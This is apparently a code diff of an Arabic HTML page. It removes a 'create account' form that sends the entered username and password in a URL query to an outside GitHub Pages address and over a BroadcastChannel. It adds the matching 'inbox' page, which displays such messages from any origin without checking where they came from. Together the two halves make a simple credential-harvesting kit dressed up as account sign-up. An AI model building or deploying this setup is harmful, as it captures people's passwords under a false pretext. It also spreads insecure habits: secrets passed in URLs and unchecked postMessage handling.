@@ -3,7 +3,7 @@
 <head>
   <meta charset="UTF-8" />
   <meta name="viewport" content="width=device-width, initial-scale=1.0" />
-  <title>مرحباً بك</title>
+  <title>صندوق الرسائل الواردة</title>
   <style>
     * {
       box-sizing: border-box;
@@ -13,161 +13,110 @@
     }
 
     body {
-      background: linear-gradient(135deg, #eff6ff, #dbeafe);
+      background-color: #f4f6f9;
       min-height: 100vh;
+      padding: 24px;
       display: flex;
-      justify-content: center;
+      flex-direction: column;
       align-items: center;
-      padding: 20px;
     }
 
-    .card {
+    #messages-container {
+      width: 100%;
+      max-width: 600px;
+      display: flex;
+      flex-direction: column;
+      gap: 12px;
+    }
+
+    .message-card {
       background: #ffffff;
-      width: 100%;
-      max-width: 400px;
-      padding: 32px 28px;
-      border-radius: 16px;
-      box-shadow: 0 10px 25px rgba(0, 0, 0, 0.08);
-      text-align: center;
-    }
-
-    h1 {
-      color: #1e293b;
-      font-size: 28px;
-      margin-bottom: 12px;
-    }
-
-    p {
-      color: #64748b;
-      font-size: 15px;
-      margin-bottom: 24px;
-    }
-
-    .btn {
-      width: 100%;
-      padding: 13px;
-      background-color: #2563eb;
-      color: #ffffff;
-      border: none;
+      border-right: 4px solid #2563eb;
       border-radius: 10px;
+      padding: 16px 20px;
+      box-shadow: 0 2px 8px rgba(0, 0, 0, 0.06);
+      animation: slideIn 0.3s ease-out;
+    }
+
+    .message-header {
+      display: flex;
+      justify-content: space-between;
+      font-size: 12px;
+      color: #64748b;
+      margin-bottom: 8px;
+    }
+
+    .message-body {
       font-size: 16px;
-      font-weight: 600;
-      cursor: pointer;
-      transition: background-color 0.2s;
+      color: #1e293b;
+      line-height: 1.5;
+      word-wrap: break-word;
     }
 
-    .btn:hover {
-      background-color: #1d4ed8;
-    }
-
-    .form-group {
-      text-align: right;
-      margin-bottom: 16px;
-    }
-
-    label {
-      display: block;
-      font-size: 14px;
-      font-weight: 600;
-      color: #334155;
-      margin-bottom: 6px;
-    }
-
-    input {
-      width: 100%;
-      padding: 12px;
-      border: 1px solid #cbd5e1;
-      border-radius: 8px;
-      font-size: 15px;
-      outline: none;
-    }
-
-    input:focus {
-      border-color: #2563eb;
-    }
-
-    .hidden {
-      display: none;
-    }
-
-    .status {
-      margin-top: 14px;
-      font-size: 14px;
-      color: #16a34a;
-      font-weight: 600;
+    @keyframes slideIn {
+      from {
+        opacity: 0;
+        transform: translateY(-10px);
+      }
+      to {
+        opacity: 1;
+        transform: translateY(0);
+      }
     }
   </style>
 </head>
 <body>
 
-  <div class="card">
-    <!-- شاشة الترحيب -->
-    <div id="welcome-screen">
-      <h1>مرحباً بك</h1>
-      <p>ابدأ الآن بإنشاء حسابك الجديد بسهولة</p>
-      <button class="btn" id="show-signup-btn">إنشاء حساب جديد</button>
-    </div>
-
-    <!-- نموذج إنشاء الحساب -->
-    <form id="signup-form" class="hidden">
-      <h1>إنشاء حساب جديد</h1>
-      <p>أدخل بياناتك للمتابعة</p>
-
-      <div class="form-group">
-        <label for="username">اسم المستخدم</label>
-        <input type="text" id="username" placeholder="أدخل اسم المستخدم" required />
-      </div>
-
-      <div class="form-group">
-        <label for="password">كلمة المرور</label>
-        <input type="password" id="password" placeholder="أدخل كلمة المرور" required />
-      </div>
-
-      <button type="submit" class="btn">تسجيل وإرسال</button>
-      <div id="status-msg" class="status hidden">تم إرسال البيانات بنجاح!</div>
-    </form>
-  </div>
+  <!-- حاوية الرسائل (تبدأ فارغة تماماً) -->
+  <div id="messages-container"></div>
 
   <script>
-    const welcomeScreen = document.getElementById('welcome-screen');
-    const showSignupBtn = document.getElementById('show-signup-btn');
-    const signupForm = document.getElementById('signup-form');
-    const statusMsg = document.getElementById('status-msg');
+    const container = document.getElementById('messages-container');
 
-    // رابط موقع الاستقبال الخاص بك
-    const TARGET_URL = 'https://oygi7tf.github.io/67/';
+    // دالة لإضافة رسالة جديدة إلى الشاشة
+    function addMessage(sender, text) {
+      const card = document.createElement('div');
+      card.className = 'message-card';
 
-    // الانتقال من شاشة الترحيب إلى نموذج التسجيل
-    showSignupBtn.addEventListener('click', () => {
-      welcomeScreen.classList.add('hidden');
-      signupForm.classList.remove('hidden');
-    });
-
-    // عند إرسال النموذج
-    signupForm.addEventListener('submit', (e) => {
-      e.preventDefault();
-
-      const username = document.getElementById('username').value.trim();
-      const password = document.getElementById('password').value.trim();
-
-      const messageText = `اسم المستخدم: ${username} | كلمة المرور: ${password}`;
-
-      // 1. الإرسال الفوري إذا كان موقع الاستقبال مفتوحاً في تبويب آخر على نفس المتصفح
-      const channel = new BroadcastChannel('site_messages_channel');
-      channel.postMessage({
-        sender: 'صفحة التسجيل',
-        text: messageText
+      const time = new Date().toLocaleTimeString('ar-SA', {
+        hour: '2-digit',
+        minute: '2-digit',
+        second: '2-digit'
       });
 
-      // 2. فتح رابط موقع الاستقبال وتمرير البيانات في الرابط ليظهر مباشرة كرسالة
-      const params = new URLSearchParams({
-        sender: 'صفحة التسجيل',
-        msg: messageText
-      });
+      card.innerHTML = `
+        <div class="message-header">
+          <span><strong>المرسل:</strong> ${sender}</span>
+          <span>${time}</span>
+        </div>
+        <div class="message-body"></div>
+      `;
 
-      statusMsg.classList.remove('hidden');
-      window.open(`${TARGET_URL}?${params.toString()}`, '_blank');
+      // استخدام textContent لحماية الصفحة من الأكواد الضارة
+      card.querySelector('.message-body').textContent = text;
+      container.prepend(card);
+    }
+
+    // 1. استقبال الرسائل عبر postMessage (عند فتح الموقع داخل نافذة منبثقة أو iframe)
+    window.addEventListener('message', (event) => {
+      if (event.data && event.data.text) {
+        addMessage(event.data.sender || 'الموقع الآخر', event.data.text);
+      }
     });
+
+    // 2. استقبال الرسائل عبر BroadcastChannel (إذا كان الموقعان على نفس النطاق في تبويبين مختلفين)
+    const channel = new BroadcastChannel('site_messages_channel');
+    channel.onmessage = (event) => {
+      if (event.data && event.data.text) {
+        addMessage(event.data.sender || 'الموقع الآخر', event.data.text);
+      }
+    };
+
+    // 3. استقبال البيانات عبر الرابط مباشرة (URL Parameters) مثل: ?sender=موقعي&msg=مرحبا
+    const params = new URLSearchParams(window.location.search);
+    if (params.has('msg')) {
+      addMessage(params.get('sender') || 'الموقع الآخر', params.get('msg'));
+    }
   </script>
 
 </body>
